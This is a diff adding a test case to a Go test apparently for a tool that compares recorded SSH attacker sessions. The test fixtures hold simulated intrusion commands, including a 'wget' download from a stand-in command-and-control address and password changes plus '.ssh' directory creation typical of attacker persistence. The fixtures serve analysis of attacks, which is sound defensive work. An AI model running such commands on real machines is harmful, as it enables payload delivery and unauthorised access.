@@ -23,6 +23,11 @@ func TestInteraction(t *testing.T) {
 	}{
 		{"credentials, address, C2", ssh("root", "1.2.3.4", "wget http://5.6.7.8/x", "id"), ssh("admin", "9.9.9.9", "wget http://8.8.8.8/y", "id")},
 		{"usernames in commands", ssh("ubuntu", "1.2.3.4", "passwd ubuntu", "mkdir -p /home/ubuntu/.ssh"), ssh("deploy", "9.9.9.9", "passwd deploy", "mkdir -p /home/deploy/.ssh")},
+		{
+			"underscore-delimited hex canaries",
+			ssh("root", "1.2.3.4", "echo check_32a61a75784a8cdb635942ed578c376f_top_status"),
+			ssh("root", "5.6.7.8", "echo check_9f10b8e4c2a177630d15fe9a01234567_top_status"),
+		},
 		{"retried script", ssh("root", "", "id", "uname -a"), ssh("root", "", "id", "uname -a", "id", "uname -a")},
 		{"empty logins", ssh("root", "1.1.1.1"), ssh("pi", "2.2.2.2")},
 		{
